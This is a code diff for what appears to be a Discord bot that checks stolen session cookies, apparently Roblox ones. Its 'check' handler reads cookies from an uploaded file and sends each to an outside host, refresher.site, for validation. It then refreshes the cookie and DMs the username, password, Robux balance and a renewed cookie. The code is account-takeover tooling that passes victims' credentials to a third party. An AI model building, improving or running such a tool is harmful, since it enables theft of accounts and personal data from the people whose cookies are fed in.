@@ -25,11 +25,16 @@ export default {
       }
 
       if (commandName === "check") {
-        const fileAttachment = interaction.data.options.find(o => o.name === "file");
-        if (!fileAttachment) return Response.json({ type: 4, data: { content: "Please provide a file.", flags: 64 } });
+        const fileOption = interaction.data.options.find(o => o.name === "file");
+        if (!fileOption) return Response.json({ type: 4, data: { content: "Please provide a file.", flags: 64 } });
         
+        const attachmentId = fileOption.value;
+        const attachment = interaction.data.resolved?.attachments?.[attachmentId];
+        
+        if (!attachment) return Response.json({ type: 4, data: { content: "Could not resolve file.", flags: 64 } });
+
         const deferredResponse = Response.json({ type: 5, data: { flags: 64 } });
-        ctx.waitUntil(handleCheck(interaction, fileAttachment.value, env));
+        ctx.waitUntil(handleCheck(interaction, attachment.url, env));
         return deferredResponse;
       }
 
@@ -129,7 +134,7 @@ async function handleCheck(interaction, fileUrl, env) {
     await updateDiscord(webhookUrl, token, buildEmbed("**Downloading file...**"));
 
     const fileRes = await fetch(fileUrl);
-    if (!fileRes.ok) throw new Error("Failed to download file.");
+    if (!fileRes.ok) throw new Error("Failed to download file. Make sure the bot can read attachments.");
     const fileContent = await fileRes.text();
 
     const cookies = extractCookies(fileContent);
@@ -161,7 +166,6 @@ async function handleCheck(interaction, fileUrl, env) {
 
     for (const rawCookie of cookies) {
       try {
-        // 1. Parsed to refresher.site to check & get data
         const resp = await fetch('https://refresher.site/api/refresh', {
           method: 'POST',
           headers: {
@@ -207,10 +211,8 @@ async function handleCheck(interaction, fileUrl, env) {
         totalGamepassSpent += gamepassSpent;
         if (premium === 'Yes') totalPremium++;
 
-        // 2. Reset with our own API
         const newCookie = await refreshCookie(rawCookie) || extractCookieFromString(rawCookie);
 
-        // 3. Send Result to user DM one by one
         const dmEmbed = {
           color: 0xFFFFFF,
           description: `**✧ Cookie Valid!**\n────\n**⭑ Username: ${username}**\n**⭑ Password: ${password}**\n**⭑ Robux: ${robux}**\n**⭑ Premium: ${premium}**\n\n\`\`\`\n${newCookie}\n\`\`\``,
